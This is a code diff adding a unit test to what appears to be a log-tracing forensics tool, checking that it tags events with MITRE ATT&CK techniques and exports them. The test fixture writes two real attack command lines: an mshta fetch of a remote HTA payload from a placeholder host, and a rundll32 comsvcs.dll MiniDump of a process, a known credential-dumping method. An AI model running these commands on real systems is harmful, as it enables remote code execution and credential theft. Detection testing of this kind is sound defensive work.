@@ -412,6 +412,102 @@ class TestTraceGraphDB(unittest.TestCase):
                     rows_off = list(csv.DictReader(fh))
                 self.assertTrue(all(r["decoded_text"] == "" for r in rows_off))
 
+    def test_mitre_attack_in_db_search_leadup_and_extracts(self) -> None:
+        with tempfile.TemporaryDirectory(prefix="mh_mitre_db_") as tmp:
+            db_p = os.path.join(tmp, "mitre.db")
+            log_p = os.path.join(tmp, "mitre.log")
+            with open(log_p, "w", encoding="utf-8") as fh:
+                fh.write("2026-12-10 10:00:00 mshta.exe https://cdn.invalid/stage.hta\n")
+                fh.write("2026-12-10 10:01:00 rundll32.exe C:\\Windows\\System32\\comsvcs.dll, MiniDump 640 C:\\Temp\\l.dmp full\n")
+
+            env = os.environ.copy()
+            env["PYTHONPATH"] = _SRC_DIR
+            p = subprocess.run(
+                [sys.executable, "-B", "-m", "motlhala", "trace", "--db", db_p, f"wkst01:edr={log_p}"],
+                capture_output=True, text=True, env=env,
+            )
+            self.assertEqual(p.returncode, 0, p.stderr)
+
+            with trace_db.TraceGraphDB(db_p) as db:
+                hits = db.list_events(query="T1218.005")
+                self.assertEqual(hits["total"], 1)
+                ev0 = hits["events"][0]
+                self.assertIn("T1218.005", ev0["mitre_techniques"])
+                self.assertIn("Defense Evasion", ev0["mitre_tactics"])
+                self.assertTrue(any(m["url"] == "https://attack.mitre.org/techniques/T1218/005/" for m in ev0["mitre_attack"]))
+
+                all_evs = db.list_events()
+                tgt_eid = all_evs["events"][-1]["id"]
+                lu = db.get_event_leadup(tgt_eid)
+                self.assertIsNotNone(lu)
+                self.assertTrue(any("T1003.001" in s["mitre_techniques"] for s in lu["steps"]))
+
+                detail = db.get_node_detail("host:wkst01")
+                self.assertIsNotNone(detail)
+                self.assertTrue(any(st.get("mitre_techniques") for tr in detail["traces"] for st in tr["steps"]))
+
+                # Verify extracts carry ATT&CK links across all 4 formats
+                ext_csv = os.path.join(tmp, "lu.csv")
+                ext_typ = os.path.join(tmp, "lu.typ")
+                ext_md = os.path.join(tmp, "lu.md")
+                ext_json = os.path.join(tmp, "lu.json")
+                db.export_extract(scope="leadup", fmt="csv", out_path=ext_csv, event_id=tgt_eid)
+                db.export_extract(scope="leadup", fmt="typst", out_path=ext_typ, event_id=tgt_eid)
+                db.export_extract(scope="leadup", fmt="md", out_path=ext_md, event_id=tgt_eid)
+                db.export_extract(scope="leadup", fmt="json", out_path=ext_json, event_id=tgt_eid)
+
+                with open(ext_csv, encoding="utf-8", newline="") as fh:
+                    crows = list(csv.DictReader(fh))
+                self.assertIn("mitre_urls", crows[0])
+                self.assertTrue(any("https://attack.mitre.org/techniques/T1003/001/" in r["mitre_urls"] for r in crows))
+                with open(ext_typ, encoding="utf-8") as fh:
+                    self.assertIn("https://attack.mitre.org/techniques/T1003/001/", fh.read())
+                with open(ext_md, encoding="utf-8") as fh:
+                    self.assertIn("[`T1003.001`](https://attack.mitre.org/techniques/T1003/001/)", fh.read())
+                with open(ext_json, encoding="utf-8") as fh:
+                    jd = json.load(fh)
+                self.assertTrue(any(s.get("mitre_attack") for s in jd["steps"]))
+
+                # Verify get_mitre_breakdown() kill-chain ordering and mitre_filter pushdown
+                mb = db.get_mitre_breakdown()
+                self.assertGreaterEqual(mb["total_tactics"], 2)
+                self.assertGreaterEqual(mb["total_techniques"], 2)
+                tac_names = [t["tactic"] for t in mb["tactics"]]
+                self.assertIn("Defense Evasion", tac_names)
+                self.assertIn("Credential Access", tac_names)
+                self.assertLess(tac_names.index("Defense Evasion"), tac_names.index("Credential Access"))
+                t_mshta = next(t for t in mb["techniques"] if t["id"] == "T1218.005")
+                self.assertEqual(t_mshta["url"], "https://attack.mitre.org/techniques/T1218/005/")
+                self.assertIn("wkst01", t_mshta["hosts"])
+                self.assertGreaterEqual(t_mshta["findings"], 1)
+
+                by_id = db.list_events(mitre_filter="T1218.005")
+                self.assertEqual(by_id["total"], 1)
+                self.assertIn("mshta.exe", by_id["events"][0]["text"])
+
+                by_tac = db.list_events(mitre_filter="Credential Access")
+                self.assertEqual(by_tac["total"], 1)
+                self.assertIn("comsvcs.dll", by_tac["events"][0]["text"])
+
+            # Verify RPC round-trip for mitre_breakdown and list_events with mitre_filter
+            reqs = [
+                {"id": 1, "method": "mitre_breakdown"},
+                {"id": 2, "method": "list_events", "params": {"mitre_filter": "T1218.005"}},
+                {"id": 3, "method": "list_events", "params": {"mitre_filter": "Credential Access"}},
+            ]
+            p_rpc = subprocess.run(
+                [sys.executable, "-B", "-m", "motlhala", "trace", "--db", db_p, "--_rpc"],
+                input="\n".join(json.dumps(r) for r in reqs) + "\n",
+                capture_output=True, text=True, env=env,
+            )
+            self.assertEqual(p_rpc.returncode, 0, p_rpc.stderr)
+            resps = [json.loads(ln) for ln in p_rpc.stdout.splitlines() if ln.strip()]
+            self.assertEqual(len(resps), 3)
+            self.assertTrue(all(r["ok"] for r in resps), resps)
+            self.assertGreaterEqual(resps[0]["result"]["total_techniques"], 2)
+            self.assertEqual(resps[1]["result"]["total"], 1)
+            self.assertEqual(resps[2]["result"]["total"], 1)
+
 
 if __name__ == "__main__":
     unittest.main()
